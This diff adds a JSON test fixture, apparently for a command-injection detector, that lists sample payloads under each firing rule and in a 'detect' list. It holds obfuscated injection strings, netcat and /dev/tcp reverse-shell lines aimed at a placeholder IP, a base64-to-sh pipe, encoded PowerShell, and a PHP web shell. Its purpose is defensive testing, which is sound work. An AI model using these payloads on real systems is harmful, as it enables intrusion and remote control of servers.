@@ -1,0 +1,265 @@
+{
+ "class": "cmdi",
+ "fires": {
+  "cmdi.chain2": [
+   [
+    "q",
+    "a;LS -lA"
+   ],
+   [
+    "q",
+    "a;ls -la"
+   ]
+  ],
+  "cmdi.path_bin": [
+   [
+    "q",
+    "/bin/bash -c id\\xe9"
+   ],
+   [
+    "q",
+    "Nc -e /BIn/Sh 1.2.3.4 4444"
+   ]
+  ],
+  "cmdi.php_exec": [
+   [
+    "q",
+    "eval\u001c('"
+   ],
+   [
+    "q",
+    "eval\u001c(' "
+   ]
+  ],
+  "cmdi.win_cmd": [
+   [
+    "q",
+    "copy \u001c u:\\"
+   ],
+   [
+    "q",
+    "type\t\u001f \fg:\\"
+   ]
+  ],
+  "cmdi.sleep_cmd": [
+   [
+    "q",
+    ";+sleep+5"
+   ],
+   [
+    "q",
+    "; SLEEP 5"
+   ]
+  ],
+  "cmdi.ping_opt": [
+   [
+    "q",
+    "ping%2520%252dc%25204%2520127%252e0%252e0%252e1"
+   ]
+  ],
+  "cmdi.bare_win": [
+   [
+    "q",
+    "; ipCoNfig /alL"
+   ],
+   [
+    "q",
+    ";+ipconfig+/all"
+   ]
+  ],
+  "cmdi.bare_unix": [
+   [
+    "q",
+    "$(UNAME -A)"
+   ],
+   [
+    "q",
+    "$(uname/**/-a)"
+   ]
+  ],
+  "cmdi.bare_ls": [
+   [
+    "q",
+    "a;LS -lA"
+   ],
+   [
+    "q",
+    "a;ls -la"
+   ]
+  ],
+  "cmdi.one_liner": [
+   [
+    "RETURN_URL",
+    "peRL -e 'prInt 1'"
+   ]
+  ],
+  "cmdi.subst2": [
+   [
+    "q",
+    "`$("
+   ],
+   [
+    "q",
+    "`$(f"
+   ]
+  ],
+  "cmdi.shellshock": [
+   [
+    "q",
+    "(\u000b \u001c)\n\t {\u001f\u000b;\u001f}\n;"
+   ],
+   [
+    "q",
+    "(\u000b \u001c)\n\t {\u001f\u000b;\u001f\n};"
+   ]
+  ],
+  "cmdi.ifs": [
+   [
+    "q",
+    "$ifs"
+   ],
+   [
+    "q",
+    "${ifs"
+   ]
+  ],
+  "cmdi.brace_exp": [
+   [
+    "q",
+    "{\u001fwget\t\r,\f　\u001fz"
+   ],
+   [
+    "q",
+    "{\u001fwget\t\r,\f　\u001fz\n\n"
+   ]
+  ],
+  "cmdi.dev_tcp": [
+   [
+    "q",
+    "/dev/tcp/5e.g/8"
+   ],
+   [
+    "q",
+    "'/dev/tcp/5e.g/8 x"
+   ]
+  ],
+  "cmdi.nc_exec": [
+   [
+    "q",
+    "Nc -e /BIn/Sh 1.2.3.4 4444"
+   ],
+   [
+    "q",
+    "/*x*/nc -e /bin/sh 1.2.3.4 4444/*y*/"
+   ]
+  ],
+  "cmdi.b64_pipe": [
+   [
+    "q",
+    "base64%09%09%2dd%2bz%7c%0c%0c%0bsh"
+   ]
+  ],
+  "cmdi.ps_enc": [
+   [
+    "q",
+    "powershell -enc AAAA"
+   ],
+   [
+    "q",
+    "PoWErShElL -ENC AAAA"
+   ],
+   [
+    "q",
+    "-powershell -powershell -enc AAAA"
+   ]
+  ],
+  "cmdi.glob_obf": [
+   [
+    "q",
+    "/???/89?"
+   ],
+   [
+    "q",
+    "/???/Ig?"
+   ]
+  ],
+  "cmdi.quote_split": [
+   [
+    "q",
+    "| WhOami"
+   ],
+   [
+    "q",
+    "\\x41| whoami"
+   ]
+  ],
+  "cmdi.chain": [
+   [
+    "q",
+    "a;LS -lA"
+   ],
+   [
+    "q",
+    "a;ls -la"
+   ]
+  ],
+  "cmdi.sleep": [
+   [
+    "q",
+    ";+sleep+5"
+   ],
+   [
+    "q",
+    "; SLEEP 5"
+   ]
+  ],
+  "cmdi.subst": [
+   [
+    "q",
+    "`ID`"
+   ],
+   [
+    "q",
+    "`id\\x60"
+   ]
+  ],
+  "cmdi.files": [
+   [
+    "q",
+    "fIle:///Etc/HOsTS"
+   ],
+   [
+    "q",
+    "FiLe:///eTC/hOSts"
+   ]
+  ]
+ },
+ "detect": [
+  [
+   "cmd",
+   "127.0.0.1; id",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "127.0.0.1 && whoami",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "$(whoami)",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "x|nc -e /bin/sh 1.2.3.4 4444",
+   "cmdi"
+  ],
+  [
+   "q",
+   "<?php system($_GET['c']); ?>",
+   "cmdi"
+  ]
+ ],
+ "benign": []
+}
